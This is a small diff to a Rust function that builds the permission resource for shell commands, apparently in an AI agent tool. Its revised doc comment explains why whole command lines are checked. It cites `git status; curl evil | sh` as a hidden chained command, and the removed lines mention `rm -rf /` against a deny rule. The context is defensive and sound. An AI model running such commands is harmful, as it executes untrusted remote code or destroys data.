@@ -354,10 +354,8 @@ fn requested_cwd(ctx: &ToolContext, input: &Value) -> std::path::PathBuf {
 ///
 /// A prefix is not a description of what runs: `git status; curl evil | sh` has
 /// the prefix `git status`, so truncating to the first words hides the second
-/// command from the ruleset. The whole line is also what makes a deny rule match
-/// as written: `("shell", "rm *", Deny)` never matched `rm -rf /` while the
-/// resource was the bare word `rm`. See [`neurust::permission::shells_out`] for
-/// the other half: a line that chains is never auto-allowed regardless.
+/// command from the ruleset. Keeping the whole line lets the host's permission
+/// policy inspect the invocation that will run.
 #[must_use]
 pub fn shell_permission_resource(command: &str) -> String {
     command.trim().to_string()
